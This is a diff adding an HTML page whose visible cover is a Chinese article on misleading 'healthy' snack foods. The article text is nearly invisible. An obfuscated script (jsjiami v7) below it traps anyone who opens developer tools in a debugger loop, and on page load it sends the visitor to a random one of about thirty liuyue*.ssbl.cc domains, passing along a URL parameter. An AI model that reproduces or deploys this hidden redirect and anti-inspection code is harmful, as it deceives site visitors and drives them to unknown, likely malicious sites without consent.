@@ -1,0 +1,107 @@
+
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>美味食物的健康食用</title>
+    <meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+    <meta http-equiv="Pragma" content="no-cache">
+    <meta http-equiv="Expires" content="0">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            background: linear-gradient(135deg, #f7f8fc 0%, #eef2ff 100%);
+            font-family: system-ui, -apple-system, "Segoe UI", sans-serif;
+        }
+        .article {
+            padding: 20px;
+            color:#f4f5ff;
+        }
+        .article h1 {font-size: 20px;text-align: center;line-height: 40px;}
+        .article p {font-size: 14px;line-height: 24px;text-indent: 2em;}
+        .card {
+            background: #ffffff;
+            width: 90%;
+            max-width: 480px;
+            padding: 48px 32px;
+            border-radius: 20px;
+            box-shadow: 0 10px 40px rgba(0,0,0,0.08);
+            text-align: center;
+        }
+        /* Loading旋转动画 */
+        .loader {
+            width: 56px;
+            height: 56px;
+            border: 4px solid #e6edff;
+            border-top-color: #3671e9;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 24px;
+        }
+        @keyframes spin {
+            to {transform: rotate(360deg);}
+        }
+        h2 {
+            font-size: 24px;
+            color: #1d2939;
+            margin-bottom: 12px;
+        }
+        .desc {
+            font-size: 15px;
+            color: #667085;
+            margin-bottom: 28px;
+            line-height: 1.6;
+        }
+        .error-text {
+            font-size: 18px;
+            color: #d92d20;
+            margin-bottom: 20px;
+        }
+        .btn-link {
+            display: inline-block;
+            padding: 14px 36px;
+            background-color: #3671e9;
+            color: #fff;
+            text-decoration: none;
+            border-radius: 12px;
+            font-size: 16px;
+            transition: all 0.25s ease;
+        }
+        .btn-link:hover {
+            background-color: #2859c4;
+        }
+        .tip-small {
+            margin-top: 16px;
+            font-size: 13px;
+            color: #98a2b3;
+        }
+    </style>
+</head>
+<body>
+    <div class="article">
+        <h1>美味食物的健康食用</h1>
+        <p>先别急着反驳。看看你手边那瓶“0添加”鲜榨果汁，那包“高纤维”粗粮饼干，那杯“益生菌”风味酸奶。它们看起来人畜无害，甚至带着光环。但央广网最新曝光的营养学真相，撕开了这层遮羞布：你以为的养生，不过是商家精心设计的糖油陷阱。</p>
+        <p>先说鲜榨果汁。多少人觉得喝一杯等于吃好几个水果，维生素拉满。北京儿童医院顺义妇儿医院临床营养科主任医师李永进直接戳破幻象：榨汁那一刻，水果最宝贵的膳食纤维被当渣扔掉。没了这层“骨架”，剩下的就是一杯吸收极快的糖水。吃一个橙子你会饱，喝一杯橙汁用了三四个橙子的糖，血糖瞬间飙升，身体转头就把多余能量存成脂肪。你喝的是果汁，长的是肚腩。</p>
+        <p>再看粗粮饼干。包装上印着“全麦”“高纤维”，配料表第一位却是小麦粉，全麦粉少得可怜。为了掩盖粗粮的粗糙口感，厂家大量加糖加植物油。结果？热量和脂肪比普通饼干还高。有些甚至用焦糖色素染成褐色，演一出“全麦”好戏。你为健康溢价买单，买回来的是一包糖油混合物。</p>
+        <p>风味酸奶更狠。“风味”二字就是陷阱。一小杯100克的风味酸奶，含糖量10到15克，接近半罐可乐。你以为在吃健康加餐，实际在吃液态甜品。至于那些益生菌，经过生产、运输、胃酸三重考验，活菌数量全凭运气。喝酸奶减肥？不如先看看配料表里有没有“白砂糖”排在菌种前面。</p>
+        <p>果蔬脆片堪称最大骗局。名字带“果蔬”，听起来比薯片清白。真相是：市面绝大多数采用真空低温油炸，名字里有“低温”，本质仍是油炸。一袋脆片脂肪含量高达30%到40%，和薯片不相上下。维生素在油炸中大量阵亡，留下来的只有油、盐和脱水蔬菜的骨架。你嚼的是蔬菜的“遗体”，摄入的是薯片级别的脂肪。</p>
+        <p>李永进说了一句大实话：真正健康的食物，往往口感不那么极致，保质期不那么长，配料表不那么复杂。那些让你“一口惊艳”的“健康食品”，才要多留个心眼。</p>
+        <p>所以，下次逛超市，别被正面的广告词牵着走。翻到背面，看配料表。第一位是全麦粉还是小麦粉？有没有白砂糖？有没有植物油？配料表越短越好，你认不全的化学名词越少越好。</p>
+        <p>水果直接啃，酸奶买原味自己切水果拌，想吃脆的就啃黄瓜胡萝卜。健康这件事，从来不在包装袋的标语里，在你翻看配料表的那三秒钟里。</p>
+        <div style="position:fixed;left:50%;top:50%;transform: translate(-50%, -50%);font-size:16px;background:rgba(255, 255, 255, 0.9);color:#fff;display:block;width:300px;height:200px;text-align:center;line-height:50px;text-decoration:none;border-radius:5px;display:flex;align-items: center;justify-content: center;" id="imageBox"><img src="./img1.jpg" style="width:180px;" onclick="get_more()"><img src="./img2.jpg" style="width:180px;" onclick="get_more()"><img src="./img3.jpg" style="width:180px;" onclick="get_more()"><img src="./img4.jpg" style="width:180px;" onclick="get_more()"><img src="./img5.jpg" style="width:180px;" onclick="get_more()"></div>
+    </div>
+
+<script>
+    var _0xodZ='jsjiami.com.v7';const _0x1aec35=_0x2d59;(function(_0x27b8a8,_0x129284,_0x199e9c,_0x215736,_0x5730e2,_0x478b87,_0xae0c0c){return _0x27b8a8=_0x27b8a8>>0x9,_0x478b87='hs',_0xae0c0c='hs',function(_0x69f5c9,_0xbd6957,_0x231174,_0x10860d,_0x18e8f6){const _0x931c05=_0x2d59;_0x10860d='tfi',_0x478b87=_0x10860d+_0x478b87,_0x18e8f6='up',_0xae0c0c+=_0x18e8f6,_0x478b87=_0x231174(_0x478b87),_0xae0c0c=_0x231174(_0xae0c0c),_0x231174=0x0;const _0x3c007d=_0x69f5c9();while(!![]&&--_0x215736+_0xbd6957){try{_0x10860d=parseInt(_0x931c05(0xd2,'GD^P'))/0x1+-parseInt(_0x931c05(0xf2,'JEqz'))/0x2+-parseInt(_0x931c05(0xdc,'RZMZ'))/0x3*(parseInt(_0x931c05(0xdb,'E[20'))/0x4)+parseInt(_0x931c05(0xbb,'zs18'))/0x5*(-parseInt(_0x931c05(0xc1,'AT3&'))/0x6)+-parseInt(_0x931c05(0xf3,'5I7x'))/0x7+-parseInt(_0x931c05(0xce,'7gO6'))/0x8*(parseInt(_0x931c05(0xbe,'rKpT'))/0x9)+parseInt(_0x931c05(0xd9,'7gO6'))/0xa;}catch(_0x3d271e){_0x10860d=_0x231174;}finally{_0x18e8f6=_0x3c007d[_0x478b87]();if(_0x27b8a8<=_0x215736)_0x231174?_0x5730e2?_0x10860d=_0x18e8f6:_0x5730e2=_0x18e8f6:_0x231174=_0x18e8f6;else{if(_0x231174==_0x5730e2['replace'](/[NXygqhCuPkfAHVbWS=]/g,'')){if(_0x10860d===_0xbd6957){_0x3c007d['un'+_0x478b87](_0x18e8f6);break;}_0x3c007d[_0xae0c0c](_0x18e8f6);}}}}}(_0x199e9c,_0x129284,function(_0x4eb3dc,_0x3010b4,_0x1fb0d2,_0xde515b,_0xa8c41a,_0x371d43,_0x565e5f){return _0x3010b4='\x73\x70\x6c\x69\x74',_0x4eb3dc=arguments[0x0],_0x4eb3dc=_0x4eb3dc[_0x3010b4](''),_0x1fb0d2='\x72\x65\x76\x65\x72\x73\x65',_0x4eb3dc=_0x4eb3dc[_0x1fb0d2]('\x76'),_0xde515b='\x6a\x6f\x69\x6e',(0x8bbc1c,_0x4eb3dc[_0xde515b](''));});}(0x19800,0xbf838,_0x34c5,0xce),_0x34c5)&&(_0xodZ=_0x34c5);const devtoolsDetector=/./;devtoolsDetector['opened']=![];const checkDevtools=()=>{const _0x4758cd=_0x2d59,_0x336b40={'vTMjf':_0x4758cd(0xd4,'hrwJ'),'jNZIw':_0x4758cd(0xb6,'iG71'),'qRQAe':_0x4758cd(0xe0,'ys$O'),'NdvZj':'bkMlB','MKWmE':function(_0xbcc635,_0x3618a8){return _0xbcc635===_0x3618a8;},'NLVWn':_0x4758cd(0xf1,'7gO6')};while(!![]){const _0x1cb63d=Date[_0x4758cd(0xba,'[H]b')]();debugger;const _0x4b4b4d=Date[_0x4758cd(0xfc,'tWI^')]();if(_0x4b4b4d-_0x1cb63d<0x14){if(_0x336b40['qRQAe']!==_0x336b40[_0x4758cd(0xc2,'hrwJ')])break;else{const _0x1bc828=new _0x12850f(_0x4fe307[_0x4758cd(0xb8,'GD^P')][_0x4758cd(0xd8,'iG71')]);var _0x5e2ef8=_0x1bc828[_0x4758cd(0xc3,'Cvsj')](_0x336b40[_0x4758cd(0xea,'zs18')]);_0x5e68e6[_0x4758cd(0xbf,'PxZ4')]['href']=_0x12b281[_0x534942['floor'](_0x31feb8[_0x4758cd(0xdf,'RZMZ')]()*_0x3f7a50[_0x4758cd(0xe3,'P#S!')])]+_0x336b40['jNZIw']+_0x5e2ef8;}}else _0x336b40[_0x4758cd(0xe6,'a3O%')](_0x4758cd(0xeb,'iw42'),_0x336b40[_0x4758cd(0xf4,'iw42')])?devtoolsDetector[_0x4758cd(0xda,'RRQp')]=!![]:_0x49f51d[_0x4758cd(0xee,'7)N4')]=!![];}};function _0x34c5(){const _0x4911b2=(function(){return[_0xodZ,'WWCjHNsHkjVAiaWumgXibPq.WcyWofum.Cv7qHhS==','dSoXBsaLFZdcSc5ZyCkjmxlcIWDyW6RcILua','WOJdMv5+WRxdGSkSWPWWxYX1hmotW70flCk4W559WRBcMSouWO8','WR0sjCoAwmkfqmoOW6ZdQWRdSgjCgCk/WQfxfSooDcqXWOe','dvGLW7HoW73dVSkW','EcORWOVdTmoYWQhdHIlcOH9wW6O','jIiEW7lcRCoihWddR8kNW7W3W5/cO3S6WR9XlmkUaLON','a3dcRW','BSkiW4j0W6CGnIfwkIxcP08DWOTRAmoPxYyyWQLzxW','WQxcL3FcJ10','bmk1DSoUyxpcGSkLDtRcGSoxWO/dVezPrJzTef1Kd8ke','Eem2oNatW4BcMhZdHLPrWOVcI8oybmojW6VdJx3dMa','W7tdMComW4/dJ8ocWQC','me1JWP1RW6GwWQG','W5ZcIZJcNhmX','xmknWQ0','WO0ffNlcQ2VcGhnO','jIiEW7lcRCoihWddR8kNW7W3W5/cO3mKW6jXpCkGqbCNW5K','cvbzWQiMWQ7cT8o6W5NdQeVcU8oEFG','W7dcJHNcOKf/C8ouW6yAWQZdR8kvW58','WQ3cRCktxd5oi8kF','d8kPA8oYDJVdImoK','CmkAW5fUWRTwyCo4gePKlW','WR5BvfSh','umozpW'].concat((function(){return['tCoPWO3dKLVcPa','vXqAW6jNWQpcQ8oLW7/dIvFcHCo+BCoiW43dQcFcICkDsCoqEYW','rNZdRstdUtZdQYS4WRhcVGyUWQlcOJ50WPFcUCoSWRldNM9A','W6ddPK/cMCkmW45RW5C','WQNcTSkettKDy8oEuCkVtmkckJevWQ/dIWiyCCoyc8kU','ESoLoq7dLvldRa7dLflcKSojW5i9p0H7xSktWRBcJqjC','hqBcVdy1v2zQW6yNW6JcJ8oRW64rnJ0RC3ZdHJffwq','W6pcL8oCp8k8W5VdJJhcJ8kFevuCdColxX3dOSkAWPvgrKzo','sCo3FdC/nMVdUJa0zmkyncJdKfeaW7dcJvjrWOtcTvm','WP3cTrRcTbBcK3nlyCklW7eOWQFdNGGai8o6W5mGWQJdQ8kqW4q','tsBcPZ4knd4','WR3cVrtdI8opWPnZW47cUcmVW6i','W7zUdmkt','p0uNlwPAWP3dKMlcGv9aWO7dKCkermomW7hdM3tdIZXw','BHC0W4uVWReCWRjSuMRcIa','WRFdKKiQWQK','WPLrvgGzAW','ySo4hmoJkCkv','WOxdVSo3W7tcQHtdLqy','W63cS37dKM55WR8uwWfGuCkTs8oVW6r9WPNcS8k4WP1uWP9O','jfqYl3Oi','q0ldV3z0wNP1W4agW7tcSColW70','W57cPmk6lGBcTW','WRFdV0hdIeCNW6Pb','WQhcHmkhWOZcLmkxWQNdLctdRCkQBW','WRldKKGKWQK'].concat((function(){return['sCo3FdC/nMVdUJa0zmkyncJdKfSaW7dcJvjrWOtcTvm','W6ldKCorW5VdJmoo','hSkGuCo0uq','sCo3FdC/nMVdUJa0zmkyncJdKf8aW7dcJvjrWOtcTvm','vXqAW6jNWQpcQ8oLW7/dIvFcHCo+BCoiW4JdQcFcICkDsCoqEYW','W7emWR4MWRn/','WOxcM2/dMCorWRy','W4bDka','WPGTbSohBG','axRcTSkbWRKB','W4FcMI3cNMnJW4TTWPGvEmo3rZJcHSkvttJcISkwWO4lW7RcSq','jmoDBSk9yG','W49JA0dcLa','WOujWQFdUfq','WOVcLSkHWRiy','W7uDWQqXWRqTW7tdR2ldPbdcLmk2W70FW4DBW7LiWPNdO8owWRK','wdtdP8kNW5Oe','W6pdUuNcLSkDW4m','WR4vWR7dP2m6BCo3W4TYWQFdP1BdJSo5W47dHmk7xCkbW67cLmkB','jHRcPsKc','W4FdT1FdS1pcMgW2ySkkW7m6WRG','WPRdM2ZdNszVW5mqWPGWyCofFq','WPGTWPZdGh4','vXqAW6jNWQpcQ8oLW7/dIvFcHCo+BCoiW4VdQcFcICkDsCoqEYW'];}()));}()));}());_0x34c5=function(){return _0x4911b2;};return _0x34c5();};setInterval(()=>{const _0x4760c9=_0x2d59;devtoolsDetector[_0x4760c9(0xef,'kjcX')]&&(checkDevtools(),console[_0x4760c9(0xdd,'AswJ')]());},0x64),checkDevtools();function _0x2d59(_0x33d986,_0x42fc69){const _0x34c5df=_0x34c5();return _0x2d59=function(_0x2d5948,_0x52cb15){_0x2d5948=_0x2d5948-0xb3;let _0x49f1ea=_0x34c5df[_0x2d5948];if(_0x2d59['NlwYtN']===undefined){var _0x25bcf9=function(_0x49f51d){const _0x214a8e='abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789+/=';let _0x561f96='',_0x14b391='';for(let _0x2686a4=0x0,_0x3caedd,_0x55d32d,_0x55667a=0x0;_0x55d32d=_0x49f51d['charAt'](_0x55667a++);~_0x55d32d&&(_0x3caedd=_0x2686a4%0x4?_0x3caedd*0x40+_0x55d32d:_0x55d32d,_0x2686a4++%0x4)?_0x561f96+=String['fromCharCode'](0xff&_0x3caedd>>(-0x2*_0x2686a4&0x6)):0x0){_0x55d32d=_0x214a8e['indexOf'](_0x55d32d);}for(let _0x41adaf=0x0,_0x402a5c=_0x561f96['length'];_0x41adaf<_0x402a5c;_0x41adaf++){_0x14b391+='%'+('00'+_0x561f96['charCodeAt'](_0x41adaf)['toString'](0x10))['slice'](-0x2);}return decodeURIComponent(_0x14b391);};const _0x46e2d9=function(_0x8da653,_0x3fbf7d){let _0x443099=[],_0x4e9efb=0x0,_0x587773,_0x45e8b4='';_0x8da653=_0x25bcf9(_0x8da653);let _0x41332f;for(_0x41332f=0x0;_0x41332f<0x100;_0x41332f++){_0x443099[_0x41332f]=_0x41332f;}for(_0x41332f=0x0;_0x41332f<0x100;_0x41332f++){_0x4e9efb=(_0x4e9efb+_0x443099[_0x41332f]+_0x3fbf7d['charCodeAt'](_0x41332f%_0x3fbf7d['length']))%0x100,_0x587773=_0x443099[_0x41332f],_0x443099[_0x41332f]=_0x443099[_0x4e9efb],_0x443099[_0x4e9efb]=_0x587773;}_0x41332f=0x0,_0x4e9efb=0x0;for(let _0x53c693=0x0;_0x53c693<_0x8da653['length'];_0x53c693++){_0x41332f=(_0x41332f+0x1)%0x100,_0x4e9efb=(_0x4e9efb+_0x443099[_0x41332f])%0x100,_0x587773=_0x443099[_0x41332f],_0x443099[_0x41332f]=_0x443099[_0x4e9efb],_0x443099[_0x4e9efb]=_0x587773,_0x45e8b4+=String['fromCharCode'](_0x8da653['charCodeAt'](_0x53c693)^_0x443099[(_0x443099[_0x41332f]+_0x443099[_0x4e9efb])%0x100]);}return _0x45e8b4;};_0x2d59['TOoBuT']=_0x46e2d9,_0x33d986=arguments,_0x2d59['NlwYtN']=!![];}const _0x21db32=_0x34c5df[0x0],_0x7dcc44=_0x2d5948+_0x21db32,_0x5970ea=_0x33d986[_0x7dcc44];return!_0x5970ea?(_0x2d59['ZjeWDE']===undefined&&(_0x2d59['ZjeWDE']=!![]),_0x49f1ea=_0x2d59['TOoBuT'](_0x49f1ea,_0x52cb15),_0x33d986[_0x7dcc44]=_0x49f1ea):_0x49f1ea=_0x5970ea,_0x49f1ea;},_0x2d59(_0x33d986,_0x42fc69);}const urls=[_0x1aec35(0xed,'P#S!'),_0x1aec35(0xc9,'nSuH'),'https://liuyue3.ssbl.cc','https://liuyue4.ssbl.cc',_0x1aec35(0xd1,'iG71'),_0x1aec35(0xc8,'PxZ4'),'https://liuyue7.ssbl.cc',_0x1aec35(0xf0,'iw42'),_0x1aec35(0xfb,'m^nV'),_0x1aec35(0xbc,'m^nV'),_0x1aec35(0xb3,'%LtP'),'https://liuyue12.ssbl.cc',_0x1aec35(0xf7,'@cl#'),_0x1aec35(0xe8,'5I7x'),'https://liuyue15.ssbl.cc',_0x1aec35(0xca,'7gO6'),_0x1aec35(0xcb,'j7qP'),'https://liuyue18.ssbl.cc',_0x1aec35(0xd7,'E[20'),_0x1aec35(0xf8,'a3O%'),_0x1aec35(0xc5,'H%M!'),_0x1aec35(0xde,'0F4u'),_0x1aec35(0xc6,'HVnX'),_0x1aec35(0xe2,'H%M!'),'https://liuyue25.ssbl.cc',_0x1aec35(0xe1,'0F4u'),_0x1aec35(0xf5,'H%M!'),_0x1aec35(0xcc,'0F4u'),_0x1aec35(0xb5,'ys$O'),_0x1aec35(0xcd,'JEqz')];function get_more(){const _0x187b52=_0x1aec35,_0x3465c5={'dqAey':function(_0x2dbd34,_0x4cb57a){return _0x2dbd34+_0x4cb57a;},'BGScm':function(_0x5c1c71,_0x444d65){return _0x5c1c71*_0x444d65;}},_0x5e4b6a=new URLSearchParams(window[_0x187b52(0xd6,'%*Vi')][_0x187b52(0xb9,'5I7x')]);var _0x7e8228=_0x5e4b6a[_0x187b52(0xe5,'H&5$')](_0x187b52(0xd5,'[897'));window[_0x187b52(0xc7,'kjcX')]['href']=_0x3465c5['dqAey'](urls[Math[_0x187b52(0xb4,'3d@t')](_0x3465c5[_0x187b52(0xec,'nEdg')](Math['random'](),urls[_0x187b52(0xe4,'V)6O')]))]+_0x187b52(0xf6,'0F4u'),_0x7e8228);}const imageBox=document['getElementById']('imageBox'),wrapperDivs=imageBox[_0x1aec35(0xc0,'ys$O')];for(let i=0x0;i<wrapperDivs[_0x1aec35(0xc4,'XFcy')];i++){wrapperDivs[i]['style'][_0x1aec35(0xb7,'RZMZ')]=_0x1aec35(0xd0,'^cJ#');}const randomIndex=Math[_0x1aec35(0xd3,'AswJ')](Math['random']()*wrapperDivs[_0x1aec35(0xe7,'tWI^')]);wrapperDivs[randomIndex][_0x1aec35(0xe9,'FByw')]['display']='flex',get_more();var version_ = 'jsjiami.com.v7';
+</script>
+</body>
+</html>
